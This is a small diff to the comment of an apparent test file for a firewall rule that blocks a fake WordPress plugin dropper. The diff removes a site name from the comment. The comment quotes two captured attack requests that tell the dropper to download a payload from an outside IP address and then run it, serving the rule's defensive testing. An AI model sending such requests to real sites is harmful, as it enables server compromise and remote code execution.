@@ -1,6 +1,6 @@
 -- Tests for rule 440 (rule_plugin_dropper_cmd, WAF_BACKDOOR, block): the
 -- command call of a fake-plugin dropper on its own PHP file. The two calls
--- seen on vol2.gr (titan, 2026-11-04), right after the plugin upload:
+-- seen on 2026-11-04, right after the plugin upload:
 --   GET /wp-content/plugins/wp-m9xxwfjz24/wp-m9xxwfjz24.php?task=download&url=http://151.245.195.51/bog
 --   GET /wp-content/plugins/wp-m9xxwfjz24/wp-m9xxwfjz24.php?task=run
 
